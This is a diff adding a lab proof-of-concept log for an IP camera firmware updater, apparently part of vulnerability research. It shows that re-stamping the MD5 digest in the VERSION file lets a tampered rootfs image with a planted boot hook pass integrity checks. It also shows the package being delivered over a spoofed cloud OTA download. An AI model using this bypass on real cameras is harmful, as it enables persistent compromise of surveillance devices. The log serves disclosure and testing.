@@ -1,0 +1,453 @@
+=== B16-10 POC BEGIN ===
+### [0] emulated device
+kernel: Linux 6.1.0-50-armmp #1 SMP Debian 6.1.176-1 (2026-07-02) armv7l
+PID 1: init
+updater under test (vendor binary, unmodified):
+-rwxr-xr-x    1 root     root        139592 Mar  9  2021 /program/bin/update_move
+-rwxr-xr-x    1 root     root         29868 Dec 28 18:47 /tmp/bin/flashwrite
+-rwxr-xr-x    1 root     root        139592 Dec 28 18:47 /tmp/bin/update
+6b0d936948b8efff5aab4db321c1f609  /tmp/bin/update
+6b0d936948b8efff5aab4db321c1f609  /program/bin/update_move
+mtd partitions in the VM:
+dev:    size   erasesize  name
+
+### [A] CONTROL - original vendor package
+staged VERSION:
+VER_COMP V1.0                   VER_NEW V1.0                   999bb2539e796fd25717fd40bdc2f3a0   uimage.bin
+VER_COMP swift                  VER_NEW DIPCV100R002B02D007SP72C82 3f1f553f39253a52476113818fd7772d   program.bin
+staged program.bin md5: 3f1f553f39253a52476113818fd7772d  /tmp/update/program.bin
+--- guest command: update -tftp 0.0.0.0 all -f -nf
+locked pid file /var/run/update.pid!Update time:2026-12-28 18:47:14
+======================================================================
+                           Start update                               
+======================================================================
+             total       used       free     shared    buffers     cached
+Mem:        760044     107152     652892      14808          0      88476
+-/+ buffers/cache:      18676     741368
+Swap:            0          0          0
+Update By Image 
+
+update all
+mimage: src:Mimage.tar.gz,dst:/tmp/update/Mimage.tar.gz 
+program: src:program.bin,dst:/tmp/update/program.bin 
+uboot: src:u-boot.bin,dst:/tmp/update/u-boot.bin 
+version: src:VERSION,    dst:/tmp/update/VERSION 
+uimage:  src:uimage.bin, dst:/tmp/update/uimage.bin 
+customize.zip: src:customize.zip, dst:/tmp/update/customize.zip
+Patch src:, dst:
+VerType:IPC_D1202 Ver:DIPCV100R002B02D007SP72C82  
+web update
+customiz.zip is not exist
+all image exist
+MW_CTRL_CheckUpdateVersion 
+
+Read /tmp/update/VERSION fail
+Read All Line 3     Version Info
+     Current Version: DIPCV100R002B02D007SP72C82, VerType: IPC_D1202
+     Update  Version: DIPCV100R002B02D007SP72C82, VerType: IPC_D1202 ProgramChkSum:3f1f553f39253a52476113818fd7772d
+     Mimage bUpdate:1  CurVer: , CompVer: , NewVer:  UimageChkSum: 
+     Kernel bUpdate:1  CurVer: , CompVer: V1.0, NewVer: V1.0 UimageChkSum: 999bb2539e796fd25717fd40bdc2f3a0
+     Program bUpdate:1  CurVer: DIPCV100R002B02D007SP72C82, CompVer: swift, NewVer: DIPCV100R002B02D007SP72C82 ChkSum: 3f1f553f39253a52476113818fd7772d
+
+Program.bin chkSum OK
+Program.bin chkSum OK
+File /proc/driver/flashtype Open Fail
+
+Check:Version Match
+/bin/sh: updateflag: not found
+
+check decode[0]
+
+Start update uimage Mode:0
+
+#
+flashwrite /tmp/update/uimage.bin /dev/mtd_kernel >/dev/null 2>>/var/log/update.log failed No such file or directoryfopen /tmp/LAPI.conf fail, error:No such file or directory
+
+
+Update failed,wait for manually reboot system
+[exit=0]
+--- /var/log/update.log (stderr of the flash stage):
+Update time:2026-12-28 18:47:14
+======================================================================
+                           Start update                               
+======================================================================
+Update By Image 
+
+update all
+mimage: src:Mimage.tar.gz,dst:/tmp/update/Mimage.tar.gz 
+program: src:program.bin,dst:/tmp/update/program.bin 
+uboot: src:u-boot.bin,dst:/tmp/update/u-boot.bin 
+version: src:VERSION,    dst:/tmp/update/VERSION 
+uimage:  src:uimage.bin, dst:/tmp/update/uimage.bin 
+customize.zip: src:customize.zip, dst:/tmp/update/customize.zip
+Patch src:, dst:
+VerType:IPC_D1202 Ver:DIPCV100R002B02D007SP72C82  
+web update
+customiz.zip is not exist
+all image exist
+MW_CTRL_CheckUpdateVersion 
+
+Read /tmp/update/VERSION fail     Version Info
+     Current Version: DIPCV100R002B02D007SP72C82, VerType: IPC_D1202
+     Update  Version: DIPCV100R002B02D007SP72C82, VerType: IPC_D1202 ProgramChkSum:3f1f553f39253a52476113818fd7772d
+     Mimage bUpdate:1  CurVer: , CompVer: , NewVer:  UimageChkSum: 
+     Kernel bUpdate:1  CurVer: , CompVer: V1.0, NewVer: V1.0 UimageChkSum: 999bb2539e796fd25717fd40bdc2f3a0
+     Program bUpdate:1  CurVer: DIPCV100R002B02D007SP72C82, CompVer: swift, NewVer: DIPCV100R002B02D007SP72C82 ChkSum: 3f1f553f39253a52476113818fd7772d
+
+Program.bin chkSum OK
+Program.bin chkSum OK
+Check:Version Match
+
+check decode[0]
+
+Start update uimage Mode:0
+
+#flashwrite: /dev/mtd_kernel: Is a directory
+
+flashwrite /tmp/update/uimage.bin /dev/mtd_kernel >/dev/null 2>>/var/log/update.log failed No such file or directory
+
+Update failed,wait for manually reboot system
+--- /tmp/update/md5.out (digest computed by the updater):
+3f1f553f39253a52476113818fd7772d
+
+### [B] TAMPERED program.bin (rootfs with a planted boot hook), ORIGINAL VERSION (stale digest)
+staged VERSION:
+VER_COMP V1.0                   VER_NEW V1.0                   999bb2539e796fd25717fd40bdc2f3a0   uimage.bin
+VER_COMP swift                  VER_NEW DIPCV100R002B02D007SP72C82 3f1f553f39253a52476113818fd7772d   program.bin
+staged program.bin md5: b92044588402c7ce076cd710c6a5c8df  /tmp/update/program.bin
+--- guest command: update -tftp 0.0.0.0 all -f -nf
+locked pid file /var/run/update.pid!Update time:2026-12-28 18:47:21
+======================================================================
+                           Start update                               
+======================================================================
+             total       used       free     shared    buffers     cached
+Mem:        760044     107156     652888      15176          0      88848
+-/+ buffers/cache:      18308     741736
+Swap:            0          0          0
+Update By Image 
+
+update all
+mimage: src:Mimage.tar.gz,dst:/tmp/update/Mimage.tar.gz 
+program: src:program.bin,dst:/tmp/update/program.bin 
+uboot: src:u-boot.bin,dst:/tmp/update/u-boot.bin 
+version: src:VERSION,    dst:/tmp/update/VERSION 
+uimage:  src:uimage.bin, dst:/tmp/update/uimage.bin 
+customize.zip: src:customize.zip, dst:/tmp/update/customize.zip
+Patch src:, dst:
+VerType:IPC_D1202 Ver:DIPCV100R002B02D007SP72C82  
+web update
+customiz.zip is not exist
+all image exist
+MW_CTRL_CheckUpdateVersion 
+
+Read /tmp/update/VERSION fail
+Read All Line 3     Version Info
+     Current Version: DIPCV100R002B02D007SP72C82, VerType: IPC_D1202
+     Update  Version: DIPCV100R002B02D007SP72C82, VerType: IPC_D1202 ProgramChkSum:3f1f553f39253a52476113818fd7772d
+     Mimage bUpdate:1  CurVer: , CompVer: , NewVer:  UimageChkSum: 
+     Kernel bUpdate:1  CurVer: , CompVer: V1.0, NewVer: V1.0 UimageChkSum: 999bb2539e796fd25717fd40bdc2f3a0
+     Program bUpdate:1  CurVer: DIPCV100R002B02D007SP72C82, CompVer: swift, NewVer: DIPCV100R002B02D007SP72C82 ChkSum: 3f1f553f39253a52476113818fd7772d
+
+Program.bin chkSum OK
+Program.bin chkSum Fail
+program checksum fail
+Check Update Version Failed
+fopen /tmp/LAPI.conf fail, error:No such file or directory
+
+
+Update failed, system will reboot right now
+[exit=1]
+--- /var/log/update.log (stderr of the flash stage):
+System will reboot normally by software now
+Update time:2026-12-28 18:47:21
+======================================================================
+                           Start update                               
+======================================================================
+Update By Image 
+
+update all
+mimage: src:Mimage.tar.gz,dst:/tmp/update/Mimage.tar.gz 
+program: src:program.bin,dst:/tmp/update/program.bin 
+uboot: src:u-boot.bin,dst:/tmp/update/u-boot.bin 
+version: src:VERSION,    dst:/tmp/update/VERSION 
+uimage:  src:uimage.bin, dst:/tmp/update/uimage.bin 
+customize.zip: src:customize.zip, dst:/tmp/update/customize.zip
+Patch src:, dst:
+VerType:IPC_D1202 Ver:DIPCV100R002B02D007SP72C82  
+web update
+customiz.zip is not exist
+all image exist
+MW_CTRL_CheckUpdateVersion 
+
+Read /tmp/update/VERSION fail     Version Info
+     Current Version: DIPCV100R002B02D007SP72C82, VerType: IPC_D1202
+     Update  Version: DIPCV100R002B02D007SP72C82, VerType: IPC_D1202 ProgramChkSum:3f1f553f39253a52476113818fd7772d
+     Mimage bUpdate:1  CurVer: , CompVer: , NewVer:  UimageChkSum: 
+     Kernel bUpdate:1  CurVer: , CompVer: V1.0, NewVer: V1.0 UimageChkSum: 999bb2539e796fd25717fd40bdc2f3a0
+     Program bUpdate:1  CurVer: DIPCV100R002B02D007SP72C82, CompVer: swift, NewVer: DIPCV100R002B02D007SP72C82 ChkSum: 3f1f553f39253a52476113818fd7772d
+
+Program.bin chkSum OK
+Program.bin chkSum Fail
+program checksum fail
+Check Update Version Failed
+
+
+Update failed, system will reboot right now
+--- /tmp/update/md5.out (digest computed by the updater):
+b92044588402c7ce076cd710c6a5c8df
+
+### [C] FORGED package - same tampered program.bin, VERSION digest re-stamped by the attacker
+staged VERSION:
+VER_COMP V1.0                   VER_NEW V1.0                   999bb2539e796fd25717fd40bdc2f3a0   uimage.bin
+VER_COMP swift                  VER_NEW DIPCV100R002B02D007SP72C82 b92044588402c7ce076cd710c6a5c8df   program.bin
+staged program.bin md5: b92044588402c7ce076cd710c6a5c8df  /tmp/update/program.bin
+--- guest command: update -tftp 0.0.0.0 all -f -nf
+locked pid file /var/run/update.pid!Update time:2026-12-28 18:47:36
+======================================================================
+                           Start update                               
+======================================================================
+             total       used       free     shared    buffers     cached
+Mem:        760044     107876     652168      15208          0      88880
+-/+ buffers/cache:      18996     741048
+Swap:            0          0          0
+Update By Image 
+
+update all
+mimage: src:Mimage.tar.gz,dst:/tmp/update/Mimage.tar.gz 
+program: src:program.bin,dst:/tmp/update/program.bin 
+uboot: src:u-boot.bin,dst:/tmp/update/u-boot.bin 
+version: src:VERSION,    dst:/tmp/update/VERSION 
+uimage:  src:uimage.bin, dst:/tmp/update/uimage.bin 
+customize.zip: src:customize.zip, dst:/tmp/update/customize.zip
+Patch src:, dst:
+VerType:IPC_D1202 Ver:DIPCV100R002B02D007SP72C82  
+web update
+customiz.zip is not exist
+all image exist
+MW_CTRL_CheckUpdateVersion 
+
+Read /tmp/update/VERSION fail
+Read All Line 3     Version Info
+     Current Version: DIPCV100R002B02D007SP72C82, VerType: IPC_D1202
+     Update  Version: DIPCV100R002B02D007SP72C82, VerType: IPC_D1202 ProgramChkSum:b92044588402c7ce076cd710c6a5c8df
+     Mimage bUpdate:1  CurVer: , CompVer: , NewVer:  UimageChkSum: 
+     Kernel bUpdate:1  CurVer: , CompVer: V1.0, NewVer: V1.0 UimageChkSum: 999bb2539e796fd25717fd40bdc2f3a0
+     Program bUpdate:1  CurVer: DIPCV100R002B02D007SP72C82, CompVer: swift, NewVer: DIPCV100R002B02D007SP72C82 ChkSum: b92044588402c7ce076cd710c6a5c8df
+
+Program.bin chkSum OK
+Program.bin chkSum OK
+File /proc/driver/flashtype Open Fail
+
+Check:Version Match
+/bin/sh: updateflag: not found
+
+check decode[0]
+
+Start update uimage Mode:0
+
+flashwrite /tmp/update/uimage.bin /dev/mtd_kernel >/dev/null 2>>/var/log/update.log failed No such file or directoryfopen /tmp/LAPI.conf fail, error:No such file or directory
+
+
+Update failed,wait for manually reboot system
+[exit=0]
+--- /var/log/update.log (stderr of the flash stage):
+Update time:2026-12-28 18:47:36
+======================================================================
+                           Start update                               
+======================================================================
+Update By Image 
+
+update all
+mimage: src:Mimage.tar.gz,dst:/tmp/update/Mimage.tar.gz 
+program: src:program.bin,dst:/tmp/update/program.bin 
+uboot: src:u-boot.bin,dst:/tmp/update/u-boot.bin 
+version: src:VERSION,    dst:/tmp/update/VERSION 
+uimage:  src:uimage.bin, dst:/tmp/update/uimage.bin 
+customize.zip: src:customize.zip, dst:/tmp/update/customize.zip
+Patch src:, dst:
+VerType:IPC_D1202 Ver:DIPCV100R002B02D007SP72C82  
+web update
+customiz.zip is not exist
+all image exist
+MW_CTRL_CheckUpdateVersion 
+
+Read /tmp/update/VERSION fail     Version Info
+     Current Version: DIPCV100R002B02D007SP72C82, VerType: IPC_D1202
+     Update  Version: DIPCV100R002B02D007SP72C82, VerType: IPC_D1202 ProgramChkSum:b92044588402c7ce076cd710c6a5c8df
+     Mimage bUpdate:1  CurVer: , CompVer: , NewVer:  UimageChkSum: 
+     Kernel bUpdate:1  CurVer: , CompVer: V1.0, NewVer: V1.0 UimageChkSum: 999bb2539e796fd25717fd40bdc2f3a0
+     Program bUpdate:1  CurVer: DIPCV100R002B02D007SP72C82, CompVer: swift, NewVer: DIPCV100R002B02D007SP72C82 ChkSum: b92044588402c7ce076cd710c6a5c8df
+
+Program.bin chkSum OK
+Program.bin chkSum OK
+Check:Version Match
+
+check decode[0]
+
+Start update uimage Mode:0
+flashwrite: /dev/mtd_kernel: Is a directory
+
+flashwrite /tmp/update/uimage.bin /dev/mtd_kernel >/dev/null 2>>/var/log/update.log failed No such file or directory
+
+Update failed,wait for manually reboot system
+--- /tmp/update/md5.out (digest computed by the updater):
+b92044588402c7ce076cd710c6a5c8df
+
+### [D] same forged package, only program.bin selected
+--- guest command: update -tftp 0.0.0.0 program.bin -f -nf
+locked pid file /var/run/update.pid!Update time:2026-12-28 18:47:43
+======================================================================
+                           Start update                               
+======================================================================
+/tmp/bin/reboot.sh: line 26: /tmp/bin/killwatchdog.sh: not found
+[lab] reboot intercepted (called as: /lab/bin/reboot -f)
+             total       used       free     shared    buffers     cached
+Mem:        760044     107996     652048      15208          0      88880
+-/+ buffers/cache:      19116     740928
+Swap:            0          0          0
+Update By Image 
+
+mimage: src:,dst: 
+program: src:program.bin,dst:/tmp/update/program.bin 
+uboot: src:,dst: 
+version: src:VERSION,    dst:/tmp/update/VERSION 
+uimage:  src:, dst: 
+customize.zip: src:, dst:
+Patch src:, dst:
+VerType:IPC_D1202 Ver:DIPCV100R002B02D007SP72C82  
+web update
+customiz.zip is not exist
+all image exist
+MW_CTRL_CheckUpdateVersion 
+
+Read /tmp/update/VERSION fail
+Read All Line 3     Version Info
+     Current Version: DIPCV100R002B02D007SP72C82, VerType: IPC_D1202
+     Update  Version: DIPCV100R002B02D007SP72C82, VerType: IPC_D1202 ProgramChkSum:b92044588402c7ce076cd710c6a5c8df
+     Mimage bUpdate:0  CurVer: , CompVer: , NewVer:  UimageChkSum: 
+     Kernel bUpdate:0  CurVer: , CompVer: V1.0, NewVer: V1.0 UimageChkSum: 999bb2539e796fd25717fd40bdc2f3a0
+     Program bUpdate:1  CurVer: DIPCV100R002B02D007SP72C82, CompVer: swift, NewVer: DIPCV100R002B02D007SP72C82 ChkSum: b92044588402c7ce076cd710c6a5c8df
+
+Program.bin chkSum OK
+File /proc/driver/flashtype Open Fail
+
+Check:Version Match
+/bin/sh: updateflag: not found
+
+check decode[0]
+
+Start update program Mode:0
+
+flashwrite /tmp/update/program.bin /dev/mtd_program >/dev/null 2>>/var/log/update.log failed No such file or directory
+Open file /config/updatestatus for update status failedfopen /tmp/LAPI.conf fail, error:No such file or directory
+
+Open file /config/updatestatus for update status failed
+
+Update failed,wait for manually reboot system
+[exit=0]
+--- /var/log/update.log (stderr of the flash stage):
+Update time:2026-12-28 18:47:43
+======================================================================
+                           Start update                               
+======================================================================
+Update By Image 
+
+mimage: src:,dst: 
+program: src:program.bin,dst:/tmp/update/program.bin 
+uboot: src:,dst: 
+version: src:VERSION,    dst:/tmp/update/VERSION 
+uimage:  src:, dst: 
+customize.zip: src:, dst:
+Patch src:, dst:
+VerType:IPC_D1202 Ver:DIPCV100R002B02D007SP72C82  
+web update
+customiz.zip is not exist
+all image exist
+MW_CTRL_CheckUpdateVersion 
+
+Read /tmp/update/VERSION fail     Version Info
+     Current Version: DIPCV100R002B02D007SP72C82, VerType: IPC_D1202
+     Update  Version: DIPCV100R002B02D007SP72C82, VerType: IPC_D1202 ProgramChkSum:b92044588402c7ce076cd710c6a5c8df
+     Mimage bUpdate:0  CurVer: , CompVer: , NewVer:  UimageChkSum: 
+     Kernel bUpdate:0  CurVer: , CompVer: V1.0, NewVer: V1.0 UimageChkSum: 999bb2539e796fd25717fd40bdc2f3a0
+     Program bUpdate:1  CurVer: DIPCV100R002B02D007SP72C82, CompVer: swift, NewVer: DIPCV100R002B02D007SP72C82 ChkSum: b92044588402c7ce076cd710c6a5c8df
+
+Program.bin chkSum OK
+Check:Version Match
+
+check decode[0]
+
+Start update program Mode:0
+flashwrite: /dev/mtd_program: Is a directory
+
+flashwrite /tmp/update/program.bin /dev/mtd_program >/dev/null 2>>/var/log/update.log failed No such file or directory
+Open file /config/updatestatus for update status failed
+Open file /config/updatestatus for update status failed
+
+Update failed,wait for manually reboot system
+--- /tmp/update/md5.out (digest computed by the updater):
+b92044588402c7ce076cd710c6a5c8df
+
+### [F] CLOUD OTA PATH - the two steps sdk_update runs after a new-version notice
+(notice faked by the attacker; the cloud name resolves to the attacker's server)
+lab /etc/hosts: 192.168.0.2 ezcloud.uniview.com
+eth0:           inet addr:192.168.0.15  Bcast:192.168.0.255  Mask:255.255.255.0
+--- guest command: /program/bin/update_http http://ezcloud.uniview.com/B16-10/update_http.zip /tmp/update/update_http.zip
+gstHttpUpdateInfo.szHostName is [ezcloud.uniview.com]
+gstHttpUpdateInfo.szDownPath is [/B16-10/update_http.zip]
+gstHttpUpdateInfo.szStorePath is [/tmp/update/update_http.zip]
+MW_CTRL_GetHostByName is [ezcloud.uniview.com]->[192.168.0.2:80]
+MW_CTRL_MakeHttpForm result is 
+GET /B16-10/update_http.zip HTTP/1.1
+Accept: */*
+Host: ezcloud.uniview.com
+
+
+rm: can't remove '/tmp/update/update_http.zip': No such file or directory
+RecvDataLenAct is [15076853], RecvDataLen is [15076853]
+gstHttpUpdateInfo check is ok
+[exit=0]
+-rw-r--r--    1 root     root      15076853 Dec 28 18:47 update_http.zip
+--- unpack step: unzip -o /tmp/update/update_http.zip -d /tmp/update/   (BusyBox unzip from the image)
+Archive:  /tmp/update/update_http.zip
+  inflating: VERSION
+  inflating: program.bin
+  inflating: uimage.bin
+--- guest command (verbatim command string in sdk_update): update -tftp 0.0.0.0 all -f -nf 1>>/var/log/update.log 2>&1
+[exit=0]
+--- /tmp/update after the run (the zip was unpacked by the BusyBox unzip step above):
+-rw-r--r--    1 root     root           355 Dec 28 18:47 VERSION
+-rw-r--r--    1 root     root            33 Dec 28 18:48 md5.out
+-rw-r--r--    1 root     root      13033472 Dec 28 18:47 program.bin
+-rw-r--r--    1 root     root       2042720 Dec 28 18:47 uimage.bin
+-rw-r--r--    1 root     root      15076853 Dec 28 18:47 update_http.zip
+VER_COMP V1.0                   VER_NEW V1.0                   999bb2539e796fd25717fd40bdc2f3a0   uimage.bin
+VER_COMP swift                  VER_NEW DIPCV100R002B02D007SP72C82 b92044588402c7ce076cd710c6a5c8df   program.bin
+b92044588402c7ce076cd710c6a5c8df  /tmp/update/program.bin
+--- /var/log/update.log, decisive lines:
+Program.bin chkSum OK
+Program.bin chkSum OK
+Open file /config/updatestatus for update status failedflashwrite: /dev/mtd_kernel: Is a directory
+flashwrite /tmp/update/uimage.bin /dev/mtd_kernel >/dev/null 2>>/var/log/update.log failed Read-only file system
+Update failed,wait for manually reboot system
+
+
+### [G] updater's own HTTP transfer mode: TAMPERED program.bin with the ORIGINAL (stale) VERSION
+--- guest command: update -http http://ezcloud.uniview.com/B16-10/update_stale.zip all -f
+[exit=0]
+--- /tmp/update after the run:
+-rw-r--r--    1 root     root      15076853 Dec 28 18:48 update_http.zip
+--- VERSION inside the zip the updater fetched (program.bin digest = vendor value 3f1f553f...):
+VER_COMP V1.0                   VER_NEW V1.0                   999bb2539e796fd25717fd40bdc2f3a0   uimage.bin
+VER_COMP swift                  VER_NEW DIPCV100R002B02D007SP72C82 3f1f553f39253a52476113818fd7772d   program.bin
+--- md5 of program.bin inside that zip (the tampered image): b92044588402c7ce076cd710c6a5c8df  -
+--- /var/log/update.log, decisive lines:
+                           Start update                               
+Finish ZipFile Parse
+Start update mimage Mode:1
+Start update uimage Mode:1
+Open file /config/updatestatus for update status failedflashwrite: /dev/mtd_kernel: Is a directory
+flashwrite /tmp/update/update_http.zip /dev/mtd_kernel 13033945 2042720 >/dev/null 2>>/var/log/update.log failed Read-only file system
+Update failed,wait for manually reboot system
+
+=== B16-10 POC END ===
